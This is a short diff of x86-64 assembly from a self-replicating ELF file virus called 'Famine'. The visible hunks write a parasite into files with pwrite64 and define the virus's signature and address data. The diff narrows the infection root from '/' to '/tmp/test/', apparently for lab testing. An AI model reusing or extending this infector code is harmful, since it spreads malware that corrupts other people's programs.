@@ -265,9 +265,6 @@ process_file:
 			mov  rax, SYS_pwrite64
 			syscall
 
-			mov  rax, r14
-			add  rax, r8                        ; new_offset + PARASITE_SIZE
-
 
 	.munmap_close:
 		mov  rax, SYS_munmap
@@ -489,7 +486,7 @@ ft_strlen:
 cdir:				db ".", 0x0
 pdir:				db "..", 0x0
 nl:					db 0xa
-rootdir:			db "/", 0x0
+rootdir:			db "/tmp/test/", 0x0
 signature:			db "Famine version 1.0 (c)oded by Yuuta - beddinao"
 sig_len:   			equ $ - signature
 virus_vaddr:		dq 0		; always keep at the end of this file
